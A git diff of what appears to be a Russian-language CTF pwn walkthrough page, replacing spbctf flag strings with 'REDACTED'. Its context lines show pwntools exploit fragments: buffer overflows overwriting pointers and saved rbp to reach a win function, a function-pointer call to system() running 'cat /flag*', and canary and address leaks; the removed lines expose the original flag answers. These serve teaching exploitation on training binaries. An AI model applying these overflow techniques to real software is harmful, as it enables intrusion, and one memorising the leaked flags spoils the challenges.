@@ -101,7 +101,7 @@ print("байты 0..7  = мусор (до указателя)")
 print("байты 8..15 =", payload[8:].hex(), "-> s =", hex(WIN_STR))
 
 # теперь puts(s) печатает то, что лежит на 0x402058, а это "WIN"
-print("puts(s) напечатает: WIN (флаг spbctf{b0e0b0cedc622b2396e0069cd5a5f568})")`,
+print("puts(s) напечатает: WIN (флаг spbctf{REDACTED})")`,
         },
         {
           type: 'code',
@@ -117,7 +117,7 @@ io.recvline()
 io.send(b"A" * 8 + p64(WIN))
 io.recvuntil(b"after read: ")
 print(io.recvall(timeout=5).decode(errors="replace"))
-# -> spbctf{b0e0b0cedc622b2396e0069cd5a5f568}`,
+# -> spbctf{REDACTED}`,
         },
         {
           type: 'sub',
@@ -140,8 +140,8 @@ p.sendline(b"2")                 # get flag
 p.recvuntil(b"Address:")
 p.sendline(hex(ROOT).encode())   # передаём АДРЕС строки-иглы, не содержимое
 print(p.recvuntil(b"==========", timeout=10).decode(errors="replace"))
-# 1 -> spbctf{345y_wr171ng_byt35}
-# 2 -> spbctf{wr174bl3_4R34_t4k3n}`,
+# 1 -> spbctf{REDACTED}
+# 2 -> spbctf{REDACTED}`,
         },
         {
           type: 'code',
@@ -189,7 +189,7 @@ print("байты 0..7 :", payload[:8], "-> до fp")
 print("байты 8..15:", payload[8:].hex(), "-> fp =", hex(WIN))
 print("осталось   :", 32 - len(payload), "байт до лимита ввода (остальное - тело буфера)")
 
-# флаг: spbctf{9c4ef124c0624b2ddbe6eb58f8be045a}`,
+# флаг: spbctf{REDACTED}`,
         },
         {
           type: 'code',
@@ -204,7 +204,7 @@ io.recvuntil(b"Before read: ")
 print("исходный fp:", io.recvline().strip())   # сверка раскладки
 io.send(b"A" * 8 + p64(WIN))
 print(io.recvall(timeout=5).decode(errors="replace"))
-# -> spbctf{9c4ef124c0624b2ddbe6eb58f8be045a}`,
+# -> spbctf{REDACTED}`,
         },
         {
           type: 'sub',
@@ -299,7 +299,7 @@ print("step1:", step1.hex())
 print("step2:", step2.hex())
 print("эпилог: ret возьмёт [F+8] = [BUF2] = WIN ->", hex(WIN))
 
-# флаг: spbctf{30e160f109ffd6f35a61833ce3249553}`,
+# флаг: spbctf{REDACTED}`,
         },
         {
           type: 'code',
@@ -315,7 +315,7 @@ io.send(b"A" * 8 + p64(BUF2 - 8))    # перетираем saved rbp на F
 io.recvuntil(b"reading 8 bytes:\\n")
 io.send(p64(WIN))                    # пишем win в buf2 = [F+8]
 print(io.recvall(timeout=5).decode(errors="replace"))
-# -> spbctf{30e160f109ffd6f35a61833ce3249553}`,
+# -> spbctf{REDACTED}`,
         },
         {
           type: 'p',
@@ -380,7 +380,7 @@ print("голова списка перезаписана на:", hex(int.from_b
 
 # шаг 1 (узнать USER_COUNT): build_chain(1) -> abort печатает USER_COUNT (n)
 # шаг 2: build_chain(USER_COUNT) -> login: пустое имя, пароль p -> setresuid(51337) -> флаг
-# флаг: spbctf{PERMian_p3r1od_END3D_250_mln_y34rs_ag0}`,
+# флаг: spbctf{REDACTED}`,
         },
         {
           type: 'sub',
@@ -410,7 +410,7 @@ call_fnptr(INIT)                         # init читает stdin в CMD@0x6010
 p.sendline(b"cat /flag* /home/*/flag* 2>/dev/null")   # это попадёт в CMD
 call_fnptr(SYS)                          # system(CMD)
 print(p.recvall(timeout=8).decode(errors="replace"))
-# -> spbctf{0v3Rfl0w_4nd_func710nZZ}`,
+# -> spbctf{REDACTED}`,
         },
         {
           type: 'callout',
@@ -458,7 +458,7 @@ for i, w in enumerate(dump_words):
 for w, offs in seen.items():
     if len(offs) >= 2:
         print(f"канарейка: {w:#018x} на смещениях {offs}")
-        print(f"ответ задачи: spbctf{{{w:#x}}}")`,
+        print(f"ответ задачи: spbctf{REDACTED}}}")`,
         },
         {
           type: 'p',
@@ -486,9 +486,9 @@ for w in samples:
     print(f"{w:#018x} -> {classify(w)}")
 
 # ответы Forenser:
-print("Canary  : spbctf{0x7a46f2eaf04f8700}")
-print("RBP     : spbctf{0x7ffc1efd6600}")
-print("Retaddr : spbctf{0x7f592c8d6cca}  (странное значение = в libc, а не в бинарь)")`,
+print("Canary  : spbctf{REDACTED}")
+print("RBP     : spbctf{REDACTED}")
+print("Retaddr : spbctf{REDACTED}  (странное значение = в libc, а не в бинарь)")`,
         },
         {
           type: 'callout',
